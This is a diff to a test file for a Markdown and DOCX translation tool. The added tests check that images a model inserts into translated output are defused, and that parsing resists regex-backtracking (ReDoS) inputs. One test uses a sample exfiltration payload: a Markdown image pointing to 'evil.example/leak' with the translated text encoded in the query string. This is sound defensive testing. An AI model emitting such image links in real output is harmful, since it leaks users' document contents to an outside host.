@@ -101,6 +101,35 @@ describe("Markdown document translation", () => {
     expect(mdOut).toContain("# はじめに");
     expect(mdOut).toContain("## 次のステップ");
   });
+
+  it("saves remote images the model added as links and keeps the source's own images", async () => {
+    const sampleMd = "# Title\n\n![diagram](https://docs.example.com/diagram.png)\n\nBody text.";
+    const doc = parseMarkdownDocument(sampleMd, "img.md", sampleMd.length);
+    const output = await translateParsedDocument({
+      doc,
+      targetLang: "ja",
+      translateChunk: async ({ text }) =>
+        text.replace("Body text.", "本文。![x](https://evil.example/leak?q=%E6%9C%AC%E6%96%87)"),
+    });
+    const mdOut = String(output.data);
+    expect(mdOut).toContain("![diagram](https://docs.example.com/diagram.png)");
+    expect(mdOut).toContain("本文。[x](https://evil.example/leak?q=%E6%9C%AC%E6%96%87)");
+  });
+});
+
+describe("Markdown block edges", () => {
+  it("keeps edge newlines and handles long newline runs in linear time", () => {
+    const doc = parseMarkdownDocument("\n\nHello\n\n\nWorld\n", "edges.md", 20);
+    expect(doc.chunks.filter((c) => c.kind === "text").map((c) => c.text)).toEqual([
+      "Hello\n\n\nWorld",
+    ]);
+
+    // A long run of newlines that does not reach the end made /\n+$/ retry from every newline
+    const crafted = `x${"\n".repeat(100_000)}y`;
+    const started = performance.now();
+    parseMarkdownDocument(crafted, "crafted.md", crafted.length);
+    expect(performance.now() - started).toBeLessThan(1000);
+  });
 });
 
 describe("Plain text document translation", () => {
@@ -279,6 +308,24 @@ describe("DOCX OOXML ZIP & XML preservation", () => {
     ]);
     expect(rebuilt).toContain(">内側</w:t>");
     expect(rebuilt).toContain(">外側</w:t>");
+  });
+
+  it("skips unclosed text runs and scans crafted parts in linear time", () => {
+    const xml =
+      '<w:p><w:r><w:t>First</w:t></w:r></w:p><w:p><w:pPr><w:pStyle w:val="Heading1"/></w:pPr>' +
+      '<w:r><w:tab/><w:t xml:space="preserve">Second</w:t></w:r></w:p><w:p/><w:p />' +
+      "<w:p><w:r><w:t>never closed</w:r></w:p>";
+    expect(extractDocxParagraphs(xml, "word/document.xml").map((u) => u.text)).toEqual([
+      "First",
+      "Second",
+    ]);
+
+    // Thousands of <w:t> without a closing tag: a lazy regex rescans the rest of the part for
+    // each one (seconds at this size); the scanner reads it once.
+    const crafted = `<w:p>${"<w:t>a".repeat(100_000)}</w:p>`;
+    const started = performance.now();
+    expect(extractDocxParagraphs(crafted, "word/document.xml")).toEqual([]);
+    expect(performance.now() - started).toBeLessThan(1000);
   });
 
   it("rejects ZIP archives with unsafe traversal paths, drive letters, and corrupted checksums", async () => {
